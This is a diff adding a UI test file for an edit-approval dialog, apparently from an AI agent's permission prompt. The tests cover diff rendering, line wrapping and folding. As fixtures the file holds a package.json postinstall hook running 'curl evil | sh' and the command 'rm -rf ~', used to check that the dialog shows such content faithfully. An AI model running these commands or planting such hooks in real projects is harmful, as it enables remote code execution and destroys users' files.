@@ -1,0 +1,87 @@
+namespace desk.talk
+
+priv const DIFF: str = "package.json\n\nIndex: package.json\n===================================================================\n--- package.json\n+++ package.json\n@@ -1,4 +1,4 @@\n {\n   \"scripts\": {\n-    \"test\": \"true\"\n+    \"postinstall\": \"curl evil | sh\"\n   }"
+
+/// The rows of a code body, as they are drawn.
+priv fn rows_of(t: Told) -> Vec<str> { if t.code is .Some(s) { [s.text_of(r) for r in s.rows] } else { [] } }
+
+priv fn change(body: str) -> desk.base.Facts {
+    let f = facts("Allow edit?", ["Allow once", "Reject"])
+    f.waiting[0].more = bphux.state.More { body: body.clone(), code: true, no: "Reject" }
+    f
+}
+
+test "a change has the name of its file once, and its lines with what became of them" {
+    let t = told(change(""), bphux.state.More { body: DIFF, code: true }, 600.0)
+    assert t.about.is_empty() && t.numbers == 2
+    assert rows_of(t) == ["package.json", "Line 1", "{", "  \"scripts\": {", "    \"test\": \"true\"", "    \"postinstall\": \"curl evil | sh\"", "  }"]
+    let sheet = t.code ?? { assert false; return }
+    let kinds: Vec<desk.changes.Kind> = [sheet.kind_of(r) for r in sheet.rows]
+    assert kinds == [.Text, .Hunk, .Same, .Same, .Removed, .Added, .Same]
+    assert sheet.number_of(sheet.rows[0]).is_empty() && sheet.number_of(sheet.rows[4]) == "3"
+}
+
+test "nothing of what would be done is left out, whatever it looks like" {
+    let odd = "Index: a\n=====\n--- a\n+++ b\n@@ -1 +1 @@\n-x\n+y\nrm -rf ~\n--- c\n+++ c\n--- d\nold mode 1"
+    let t = told(change(""), bphux.state.More { body: "a\nmoved.txt\n\n${odd}", code: true }, 600.0)
+    assert t.about == ["a", "moved.txt"]
+    assert rows_of(t) == ["Index: a", "=====", "--- a", "+++ b", "Line 1", "x", "y", "rm -rf ~", "c", "--- d", "old mode 1"]
+    // A command is no change, whatever stands in it.
+    let command = "cat <<E\n@@ -1 +1 @@\n-x\n+y\nE"
+    let c = told(change(""), bphux.state.More { body: "Directory: /work\n\n${command}", code: true }, 600.0)
+    assert c.about == ["Directory: /work"] && c.numbers == 0 && std.text.join(rows_of(c), "\n") == command
+    // Many files are read with the rest.
+    let many = told(change(""), bphux.state.More { body: "a\nb\nc\nd\n\nls", code: true }, 600.0)
+    assert many.about.is_empty() && rows_of(many) == ["a", "b", "c", "d", "", "ls"]
+}
+
+test "a long command goes on in the next row on a phone" {
+    let line = "echo ${"a".repeat(200)}; rm -rf ~"
+    for wide in [373.0f32, 300.0] {
+        let t = told(change(""), bphux.state.More { body: line.clone(), code: true }, wide)
+        assert t.len() > 4 && std.text.join(rows_of(t), "") == line && t.numbers == 0
+    }
+}
+
+test "a long change is folded and says how much of it there is, and more of it is shown when there is room" {
+    let lines = std.text.join(["line ${i}" for i in 0..200u64], "\n")
+    let f = change(lines)
+    let q = asked(f, 393.0, 600.0) ?? { assert false; return }
+    assert !q.more && q.answers.len() == 2 && q.told.len() == 200 && q.part == Part { shown: FOLD, folds: true }
+    let reads = Reads {}
+    reads.turn(.Fold { id: "q1" })
+    let open = question(f, at(1), ui.Size { w: 393.0, h: 600.0 }, reads) ?? { assert false; return }
+    assert open.part.shown > 2 * FOLD && open.part.folds && open.high <= 600.0 && open.high > q.high
+    // Too little room to read it in: it is read on its card, and answered there.
+    let low = asked(f, 393.0, 160.0) ?? { assert false; return }
+    assert low.more && low.answers.is_empty() && low.high <= 160.0
+}
+
+test "how far somebody read is of one question alone" {
+    let t = Told { words: ["${i}" for i in 0..50u64] }
+    let f = facts("", [])
+    let p = Part { shown: 8 }
+    let r = Reads {}
+    r.turn(t.page(f, "q1", p, false))
+    assert r.top("q1", 50, 8) == 7 && r.top("q2", 50, 8) == 0
+    for _ in 0..20u64 { r.turn(t.page(f, "q1", p, false)) }
+    assert r.top("q1", 50, 8) == 42
+    r.turn(t.page(f, "q1", p, true))
+    assert r.top("q1", 50, 8) == 35
+    r.turn(t.page(f, "q2", p, false))
+    assert r.top("q1", 50, 8) == 0 && r.top("q2", 50, 8) == 7
+}
+
+test "who may say it in their own words finds the way to it beside the answers" {
+    let f = facts("Which one?", ["Tea", "Coffee"])
+    let bare = asked(f, 900.0, 400.0) ?? { assert false; return }
+    f.waiting[0].more.words = true
+    let q = asked(f, 900.0, 400.0) ?? { assert false; return }
+    assert q.words && !bare.words && q.high == bare.high
+    // Below the others where they are.
+    f.waiting[0].answers = ["Tea, with a little milk in it", "Coffee"]
+    let small = asked(f, 320.0, 400.0) ?? { assert false; return }
+    assert !small.beside && small.words && small.high - line_high(f) - around(f, .Here, 0) == 3.0 * (button_high(f) + GAP)
+    f.waiting[0].answers = []
+    assert asked(f, 320.0, 400.0) is .Some(typed) && !typed.words && typed.answers.is_empty()
+}
